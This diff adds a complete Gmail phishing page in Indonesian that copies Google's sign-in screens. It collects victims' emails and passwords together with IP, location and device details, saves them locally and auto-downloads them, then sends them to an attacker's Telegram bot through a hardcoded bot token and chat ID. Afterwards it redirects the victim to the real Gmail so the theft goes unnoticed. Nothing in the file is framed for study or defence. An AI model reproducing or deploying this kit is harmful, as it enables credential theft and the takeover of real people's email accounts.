@@ -1,0 +1,263 @@
+<!-- File: google_gacor.html -->
+<!-- Phishing Gmail yang sangat realistic -->
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;font-family:'Google Sans',Roboto,Helvetica,Arial,sans-serif}
+        body{background:#fff;color:#202124;display:flex;justify-content:center;align-items:center;min-height:100vh}
+        .container{max-width:450px;width:100%;padding:48px 40px 36px}
+        .google-logo{text-align:center;margin-bottom:16px}
+        .google-logo img{height:24px}
+        .title{font-size:24px;font-weight:400;text-align:center;margin-bottom:8px}
+        .subtitle{color:#5f6368;text-align:center;margin-bottom:36px;font-size:16px}
+        .form-container{width:100%}
+        .form-container input{width:100%;padding:13px 15px;margin-bottom:20px;border:1px solid #dadce0;border-radius:4px;font-size:16px}
+        .form-container input:focus{outline:none;border-color:#1a73e8}
+        .forgot-email{color:#1a73e8;text-decoration:none;font-size:14px;margin-bottom:36px;display:block}
+        .info-text{color:#5f6368;font-size:14px;margin-bottom:36px;line-height:1.4286}
+        .info-text a{color:#1a73e8;text-decoration:none}
+        .buttons{display:flex;justify-content:space-between}
+        .create-account{color:#1a73e8;background:none;border:none;font-size:14px;font-weight:500;cursor:pointer;padding:10px}
+        .next-btn{background:#1a73e8;color:#fff;border:none;border-radius:4px;padding:10px 24px;font-size:14px;font-weight:500;cursor:pointer}
+        .footer{max-width:450px;width:100%;margin-top:24px;padding:0 40px;color:#5f6368;font-size:12px}
+        .footer-links{display:flex;flex-wrap:wrap;gap:24px;margin-bottom:8px}
+        .footer-links a{color:#5f6368;text-decoration:none}
+        .loading{display:none;text-align:center;margin:20px 0}
+        .spinner{border:3px solid #f3f3f3;border-top:3px solid #1a73e8;border-radius:50%;width:24px;height:24px;animation:spin 1s linear infinite;margin:0 auto}
+        @keyframes spin{0%{transform:rotate(0deg)}100%{transform:rotate(360deg)}}
+        .language-selector{text-align:center;margin-top:24px}
+        .language-selector select{border:none;background:none;color:#5f6368;font-size:12px;cursor:pointer}
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="google-logo">
+            <img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google">
+        </div>
+        
+        <h1 class="title">Masuk</h1>
+        <p class="subtitle">Lanjutkan ke Gmail</p>
+        
+        <div class="form-container">
+            <input type="email" id="email" placeholder="Email atau nomor telepon" autofocus>
+            <a href="https://accounts.google.com/signup" class="forgot-email">Lupa email?</a>
+            
+            <p class="info-text">
+                Bukan komputer Anda? Gunakan mode tamu untuk login secara pribadi.
+                <a href="#">Pelajari lebih lanjut</a>
+            </p>
+            
+            <div class="buttons">
+                <button class="create-account" onclick="window.location.href='https://accounts.google.com/signup'">Buat akun</button>
+                <button class="next-btn" onclick="nextStep()">Berikutnya</button>
+            </div>
+        </div>
+    </div>
+    
+    <div class="footer">
+        <div class="footer-links">
+            <a href="#">Pilih bahasa</a>
+            <a href="#">Bantuan</a>
+            <a href="#">Privasi</a>
+            <a href="#">Persyaratan</a>
+        </div>
+        <div class="language-selector">
+            <select>
+                <option>Bahasa Indonesia</option>
+                <option>English</option>
+            </select>
+        </div>
+    </div>
+    
+    <script>
+        // PASSWORD PAGE (akan muncul setelah email)
+        const passwordPage = `
+        <div class="container">
+            <div class="google-logo">
+                <img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google">
+            </div>
+            
+            <h1 class="title">Selamat datang</h1>
+            <p class="subtitle" id="userEmail"></p>
+            
+            <div class="form-container">
+                <input type="password" id="password" placeholder="Masukkan kata sandi Anda" autofocus>
+                <div class="loading" id="loading">
+                    <div class="spinner"></div>
+                    <p style="margin-top:8px;color:#5f6368">Memverifikasi...</p>
+                </div>
+                
+                <div style="margin-bottom:36px">
+                    <input type="checkbox" id="showPassword" onchange="togglePassword()">
+                    <label for="showPassword" style="color:#5f6368;font-size:14px">Tampilkan kata sandi</label>
+                </div>
+                
+                <div class="buttons">
+                    <a href="#" style="color:#1a73e8;text-decoration:none;font-size:14px" onclick="backToEmail()">Lupa kata sandi?</a>
+                    <button class="next-btn" onclick="submitPassword()">Berikutnya</button>
+                </div>
+            </div>
+        </div>
+        `;
+        
+        let capturedEmail = '';
+        let googleVictims = JSON.parse(localStorage.getItem('google_victims') || '[]');
+        
+        function nextStep() {
+            const email = document.getElementById('email').value;
+            if (!email) return;
+            
+            capturedEmail = email;
+            
+            // TRACK EMAIL
+            trackEmail(email);
+            
+            // SHOW PASSWORD PAGE
+            document.body.innerHTML = passwordPage;
+            document.getElementById('userEmail').textContent = email;
+        }
+        
+        function submitPassword() {
+            const password = document.getElementById('password').value;
+            const loading = document.getElementById('loading');
+            
+            if (!password) return;
+            
+            loading.style.display = 'block';
+            
+            // CAPTURE COMPLETE DATA
+            captureGoogleData(capturedEmail, password);
+            
+            // REDIRECT TO REAL GMAIL
+            setTimeout(() => {
+                window.location.href = 'https://mail.google.com';
+            }, 2000);
+        }
+        
+        function trackEmail(email) {
+            const trackData = {
+                email: email,
+                timestamp: new Date().toISOString(),
+                action: 'email_entered',
+                ip: 'fetching...'
+            };
+            
+            const tracks = JSON.parse(localStorage.getItem('google_tracks') || '[]');
+            tracks.push(trackData);
+            localStorage.setItem('google_tracks', JSON.stringify(tracks));
+        }
+        
+        async function captureGoogleData(email, password) {
+            // GET IP
+            let ip = 'Unknown';
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                ip = data.ip;
+            } catch (e) {}
+            
+            // GET LOCATION
+            let location = 'Unknown';
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const data = await res.json();
+                location = `${data.city || 'Unknown'}, ${data.country_name || 'Unknown'}`;
+            } catch (e) {}
+            
+            const victimData = {
+                email: email,
+                password: password,
+                ip: ip,
+                location: location,
+                time: new Date().toLocaleString(),
+                userAgent: navigator.userAgent,
+                screen: `${window.screen.width}x${window.screen.height}`,
+                cookies: navigator.cookieEnabled
+            };
+            
+            // SAVE
+            googleVictims.push(victimData);
+            localStorage.setItem('google_victims', JSON.stringify(googleVictims));
+            
+            // AUTO-SAVE FILE
+            saveGoogleFile(victimData);
+            
+            // TELEGRAM
+            sendGoogleTelegram(victimData);
+            
+            console.log('Google data captured:', victimData);
+        }
+        
+        function saveGoogleFile(data) {
+            const blob = new Blob([JSON.stringify(data, null, 2)], {type: 'application/json'});
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `google_data_${Date.now()}.json`;
+            a.click();
+        }
+        
+        function sendGoogleTelegram(data) {
+            const botToken = '8354559060:AAGItugMUkN7FuaUhoeUf1g50dsjanYRbfw';
+            const chatId = '6792667197';
+            
+            if (!botToken || !chatId) return;
+            
+            const message = `📧 NEW GMAIL VICTIM\n\n✉️ Email: ${data.email}\n🔑 Password: ${data.password}\n🌐 IP: ${data.ip}\n📍 Location: ${data.location}\n🕒 Time: ${data.time}`;
+            
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({chat_id: chatId, text: message})
+            });
+        }
+        
+        function togglePassword() {
+            const passField = document.getElementById('password');
+            passField.type = passField.type === 'password' ? 'text' : 'password';
+        }
+        
+        function backToEmail() {
+            window.location.reload();
+        }
+        
+        // PAGE LOAD TRACKING
+        window.addEventListener('load', () => {
+            console.log(`
+            🔥 GOOGLE PHISHING LOADED
+            📊 Previous victims: ${googleVictims.length}
+            🚀 Ready to capture
+            `);
+        });
+        
+        // AUTO EXPORT
+        function exportGoogleData() {
+            const allData = {
+                victims: googleVictims,
+                tracks: JSON.parse(localStorage.getItem('google_tracks') || '[]'),
+                exportTime: new Date().toISOString()
+            };
+            
+            const blob = new Blob([JSON.stringify(allData, null, 2)], {type: 'application/json'});
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `google_all_${Date.now()}.json`;
+            a.click();
+        }
+        
+        // AUTO EXPORT EVERY 10 MINUTES
+        setInterval(() => {
+            if (googleVictims.length > 0) {
+                exportGoogleData();
+            }
+        }, 600000);
+    </script>
+</body>
+</html>
+
